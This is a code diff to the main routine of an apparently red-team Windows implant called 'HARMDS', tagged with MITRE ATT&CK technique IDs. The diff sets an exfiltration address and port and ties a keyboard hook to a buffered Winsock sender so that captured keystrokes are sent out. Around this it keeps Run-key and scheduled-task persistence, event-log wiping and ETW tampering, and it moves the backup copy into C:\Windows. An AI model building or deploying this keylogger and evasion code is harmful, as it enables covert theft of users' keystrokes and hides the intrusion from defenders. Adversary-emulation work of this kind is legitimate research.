@@ -7,6 +7,7 @@
 #include "./persistence/persist.h"
 #include "./etw/session.h"
 #include "./network/tcp.h"
+#include "./sharedInfo/sharedStructs.h"
 #include "./keyboardListenerMabobberMadoodle/qwerty.h"
 
 BOOL disclaimer() {
@@ -57,6 +58,11 @@ int main() {
 	// Program startup sequence //
 	//////////////////////////////
 
+	// Define exfil IP and port
+	internetAddress = L"127.0.0.1";
+	portNumber = 4444;
+
+	// Start persistence
 	OutputDebugStringW(L"[KD - HARMDS] Begining persistence mechanisims\n");
 
 	wchar_t exeBuffer[MAX_PATH];
@@ -64,7 +70,7 @@ int main() {
 	std::wstring primaryPath = exeBuffer;
 
 	// Adds registry keys
-	std::wstring backupPath = L"C:\\Users\\Administrator\\cmdBackup\\Harmds.exe";
+	std::wstring backupPath = L"C:\\Windows\\cmdBackup\\Harmds.exe";
 	std::wstring runKeyPath = L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run";
 
 	persistence harmds(HKEY_LOCAL_MACHINE, runKeyPath);
@@ -74,32 +80,41 @@ int main() {
 
 	OutputDebugStringW(L"[KD - HARMDS] Reg keys added (T1547.001)\n");
 
-	persistence::copyToBackup(primaryPath, L"C:\\Users\\Administrator\\cmdBackup");
+	persistence::copyToBackup(primaryPath, L"C:\\Windows\\cmdBackup");
 	persistence::registerWatchdogTask(primaryPath, backupPath);
 
 	OutputDebugStringW(L"[KD - HARMDS] Scheduled task created (T1053.005)\n");
 
 	// Modifies EventViewer's config
 	eventWipe();
-	OutputDebugStringW(L"[KD - HARMDS] Event Logs were modified / removed (T1685.005)\n");
 
 	// ETW time - grabs information about connected wireless networks
 	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
 	std::thread etwThread;
 	etwThread = std::thread(StartEtwSession);
+	Sleep(500);
 
-	// Keylog Time - grabs user's keyboard input
-	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input");
-	InstallHook();
+	// Setting up the keylog exfil 
+	if (!InitializeWinsockClient(internetAddress, portNumber)) {
+		OutputDebugStringW(L"Failed to initialize Winsock client");
+	}
 
 	// Modifying ETW
 	disableETW();
 	OutputDebugStringW(L"[KD - HARMDS] ETW has been tampered with (T1055.001, T1685)");
 
-	// Exfil with Winsock
-	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil information via WinSock to an IP (T1048.003)\n");
+	// Keylog Time - grabs user's keyboard input
+	BufferedSender sender(1024, 500);
+	sender.StartAutoFlush(50);
+	sender.AddDataToSend("STARTING CONNECTION!");
+	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil keystrokes via WinSock to an IP (T1048.003)\n");
+
+	InstallHook();
+
+	// Wait
+	Sleep(100000);
+	
 	//sendTCP(L"127.0.0.1", 4444, message);
- 
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
@@ -113,3 +128,4 @@ int main() {
 	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
 	return 0;
 }
+
